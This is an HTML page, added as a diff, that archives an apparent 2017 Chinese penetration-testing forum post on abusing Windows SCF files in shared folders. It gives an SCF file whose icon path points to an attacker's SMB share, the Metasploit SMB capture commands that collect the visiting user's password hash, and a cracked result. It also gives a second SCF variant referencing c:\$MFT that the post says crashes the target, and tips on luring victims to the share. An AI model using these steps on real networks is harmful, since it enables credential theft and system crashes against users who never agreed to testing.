@@ -1,0 +1,174 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>通过SCF文件攻击网络共享文件夹并获取用户系统密码</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>通过SCF文件攻击网络共享文件夹并获取用户系统密码</h1>
+
+<div class="meta">
+
+作者：Aasron
+
+<br>
+
+发布时间：2017-11-10 09:46:00
+
+<br>
+
+浏览：5178
+
+&nbsp;&nbsp;
+
+评论：15
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">通过SCF文件攻击网络共享文件夹并获取用户系统密码</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2017-11-10 09:46:00</span>
+<span class="meta_comments"><a href="articles-42590.html#comments">15</a></span>
+                        <span class="meta_author"><a href="members-profile-11009.html" title="Aasron" rel="author" class="article-meta-data"><i class="fa fa-user"></i>Aasron</a></span>
+                        <span class="meta_eyes">5178</span>
+                                                                    </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap">通过学习看雪一篇文章对SCF文件利用攻击网络共享文件夹，由于原文有些地方没有提及，于是便尝试了一下复现，个人认为在内网渗透中某些技巧灵活运用起来能事半功倍，多学习一种新方式，就可能多一种新思路<br>
+<br>
+1.&nbsp; &nbsp; &nbsp; &nbsp; 通过创建SCF文件指向攻击者ip<br>
+2.&nbsp; &nbsp; &nbsp; &nbsp; 创建共享文件夹放入SCF文件并设置权限为公共访问<br>
+3.&nbsp; &nbsp; &nbsp; &nbsp; 浏览或上传文件到目标系统成功获取到用户系统HASH<br>
+<br>
+通过创建SCF文件，修改其中地址为攻击者ip<div id="code0"><pre><code>[Shell]<br>
+Command=2<br>
+IconFile=\\192.168.1.214\share\test.ico<br>
+[Taskbar]<br>
+Command=ToggleDesktop</code></pre></div><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1711/171110093433013320cf9cd3a2.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1711/171110093433013320cf9cd3a2.png" class="size-full visible animated" width="110px"></a></div><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1711/1711100934f4bb63cc2d0cbe46.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1711/1711100934f4bb63cc2d0cbe46.png" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+创建共享文件夹并设置权限<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1711/1711100935203f0a457e41a43b.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1711/1711100935203f0a457e41a43b.png" class="size-full visible animated" width="480px"></a></div><br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1711/17111009364aa1a39a06d22c4d.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1711/17111009364aa1a39a06d22c4d.png" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+监听smb服务<br>
+use auxiliary/server/capture/smb<br>
+设置HASH密码保存地址<br>
+set JOHNPWFILE xxxxx<br>
+<br>
+通过浏览文件夹成功获取到用户系统密码<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1711/1711100936e1b56a438b90021b.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1711/1711100936e1b56a438b90021b.png" class="size-full visible animated" width="480px"></a></div><br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1711/1711100937044923625ca85335.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1711/1711100937044923625ca85335.png" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+得到访问者电脑系统密码<br>
+第一列为用户密码，第二列为系统用户登录名<br>
+由此成功破解密码为aasron<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1711/1711100940826ed197857927d5.gif" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1711/1711100940826ed197857927d5.gif" class="size-full visible animated" width="480px"></a></div><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1711/1711100940bf47868ae2d6aa50.gif" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1711/1711100940bf47868ae2d6aa50.gif" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+提示:<br>
+1.攻击目标死机SCF文件，根据原文解释无需攻击者或被攻击者操作<div id="code1"><pre><code>[Shell]<br>
+Command=2<br>
+IconFile= c:\$MFT\123<br>
+[Taskbar]<br>
+Command=ToggleDesktop</code></pre></div>2.如果指定攻击某台系统需要对方开启写入权限并写入文件、否则则要使用本机上传SCF文件并诱使被攻击者访问<br>
+<br>
+<br>
+原文：<br>
+<div class="quote"><blockquote>https://mp.weixin.qq.com/s?__biz=MjM5NTc2MDYxMw==&amp;mid=2458286248&amp;idx=1&amp;sn=4cdbf73f47753a979024958622b468e7&amp;chksm=b181482286f6c1348bfb6be7e52716381befddb979c5e7b94335c71f9532e9691e979833df78&amp;scene=38#wechat_redirect</blockquote></div><br>
+PS:感谢看雪论坛这篇文章</div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Penetration-articles.html">渗透测试</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="https://www.t00ls.com/uc_server/data/avatar/000/01/10/09_avatar_middle.jpg" class="dzavatar"><div class="description"><a class="bio" href="members-profile-11009.html"><span>Aasron</span></a><span class="posts">6篇文章</span><span class="posts">111篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn">不断超越突破自己！</span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
